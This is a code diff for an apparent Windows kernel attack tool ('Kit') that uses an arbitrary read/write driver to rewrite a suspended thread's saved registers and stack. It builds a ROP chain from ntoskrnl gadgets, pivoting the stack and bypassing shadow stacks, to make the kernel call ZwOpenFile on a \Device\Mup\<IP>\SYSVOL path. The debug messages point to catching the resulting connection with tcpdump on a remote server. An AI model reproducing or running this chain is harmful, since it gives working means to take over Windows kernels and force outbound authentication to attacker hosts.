@@ -40,10 +40,45 @@ void Kit::FrameEdit() {
 
     ResumeThread(getthreadHandle);
     printf(" Run tcpdump on server if this is finishing with no connection.\n");
-    printf("thread ended and payload was sent :) \n");
+
+    UINT64 rHandle, rIOSbeg, rIOSend;
+    driver.Read(&rHandle, scratch + 0x80, 0x8);
+    driver.Read(&rIOSbeg, scratch + 0x88, 0x8);
+    driver.Read(&rIOSend, scratch + 0x90, 0x8);
+    printf("Returned handle: %llx, Returned IOstatus begining: %llx, Returned IOstatus end: %llx. These are all likely 0.\n", rHandle, rIOSbeg, rIOSend); //leave this if we change the syscall later we will want to return these feilds. 
 }
 
 void Kit::setupFrameEdit(UINT64 scratch, UINT64 stackbase, const char* ipAddress) {
+    //set rax and call rax.
+    driver.Write(stackbase + 0x30, offsets.ZwOpenFile + offsets.NTOSKRNLbase); // rax, immedinatly jump to openfile. 
+    driver.Write(stackbase + 0x168, offsets.NTOSKRNLbase + offsets.GADGET_jmp_rax); //rip, call rax to bypass shadow stacks and get a return address.
+
+    UINT64 newrsp = stackbase - 0x1000; //moves stack really really far forward. 
+
+    UINT64 returnSlot = newrsp - 0x8; //create a fake call, pushing this fake stack in the return address. 
+    driver.Write(stackbase + 0x180, returnSlot); //rsp rewrite with pop rsp ret gadget. 
+
+    UINT64 pivotGadget = offsets.NTOSKRNLbase + offsets.GADGET_pop_rsp_ret; // pop rsp; ret
+    driver.Write(returnSlot, pivotGadget); //push the address of the pivot gadget to the stack. The next return will grab this address. 
+
+    UINT64 originalRSP = stackbase + 0x190; // this location holds the actual stack values of the thread
+    UINT64 safeResumeRSP = originalRSP + 0x58; //moving stack up a bit so it does not get overwrititen upon resume. 
+    driver.Write(newrsp, safeResumeRSP); //places the safe function to jump to that will not blue screen on the fake stack. 
+
+
+    // now we edit the actual values of the stack frame 
+    // RCX, RDX, R8, R9 are for ZwOpenFile
+    driver.Write(stackbase + 0x38, scratch + 0x80);      // RCX, setting it to the handle. location
+    driver.Write(stackbase + 0x40, 0x0000000080100000);  // RDX, setting it to desired access. 
+    driver.Write(stackbase + 0x48, scratch + 0x50);      // R8, object attributes section we carved out earlier
+    driver.Write(stackbase + 0x50, scratch + 0x88);      // R9, Status block that does not really matter but we dont want to mangle anything. 
+
+    //these are arguments for ZwOpenFile. when call RAX occurs, hardware pushed 8 bytes . 
+    // RSP becomes newrsp - 8. 
+    //ZWopenFile looks for arguments at RSP + 0x28 and +0x30. so we subtract 8 because we are using that call to pivot. 
+    driver.Write(newrsp + 0x20, 0x7); //i dont remember any
+    driver.Write(newrsp + 0x28, 0x20); //syncronus
+
     wchar_t devPath[512] = { 0 };
     swprintf(devPath, 512, L"\\Device\\Mup\\%hs\\SYSVOL", ipAddress);
 
@@ -67,37 +102,6 @@ void Kit::setupFrameEdit(UINT64 scratch, UINT64 stackbase, const char* ipAddress
     driver.Write(scratch + 0x70, 0);  // security descriptor (null)
     driver.Write(scratch + 0x78, 0);  // securityqualityofservice(null)
 
-    UINT64 newrsp = stackbase - 0x1000; //aligns stack so we can jump from it.
-    UINT64 returnSlot = newrsp - 0x8;
-    UINT64 pivotGadget = offsets.NTOSKRNLbase + offsets.GADGET_pop_rsp_ret; // pop rsp; ret
-    
-    UINT64 originalRSP = stackbase + 0x190;
-    UINT64 safeResumeRSP = originalRSP + 0x58; //moving stack up a bit so it does not get overwrititen upon resume. 
-
-    driver.Write(returnSlot, pivotGadget);
-    driver.Write(newrsp, safeResumeRSP);
-
-
-    //these are arguments for ZwOpenFile. when call RAX occurs, hardware pushed 8 bytes . 
-    // RSP becomes newrsp - 8. 
-    //ZWopenFile looks for arguments at RSP + 0x28 and +0x30. so we subtract 8 because we are using that call to pivot. 
-    driver.Write(newrsp + 0x20, 0x7);  
-    driver.Write(newrsp + 0x28, 0x0);
-
-
-    // now we edit the actual values of the stack frame 
-    // RCX, RDX, R8, R9 are for ZwOpenFile
-    driver.Write(stackbase + 0x38, scratch + 0x80);      // RCX, setting it to the handle. location
-    driver.Write(stackbase + 0x40, 0x0000000080100000);  // RDX, setting it to desired access. 
-    driver.Write(stackbase + 0x48, scratch + 0x50);      // R8, object attributes section we carved out earlier
-    driver.Write(stackbase + 0x50, scratch + 0x88);      // R9, Status block that does not really matter but we dont want to mangle anything. 
-
     printf("Might want to bp at jmp rax, first gadget, at %llx\n", offsets.GADGET_jmp_rax+offsets.NTOSKRNLbase);
     printf("Or set breakpoint at pop rsp; ret (second gadget) at %llx\n\n", offsets.GADGET_pop_rcx_ret + offsets.NTOSKRNLbase);
-
-    //set rax and call rax.
-    driver.Write(stackbase + 0x30, offsets.ZwOpenFile+offsets.NTOSKRNLbase); // rax, immedinatly jump to openfile. 
-    driver.Write(stackbase + 0x168, offsets.NTOSKRNLbase + offsets.GADGET_jmp_rax); //rip, call rax to bypass shadow stacks and get a return address.
-
-    driver.Write(stackbase + 0x180, returnSlot);
 }
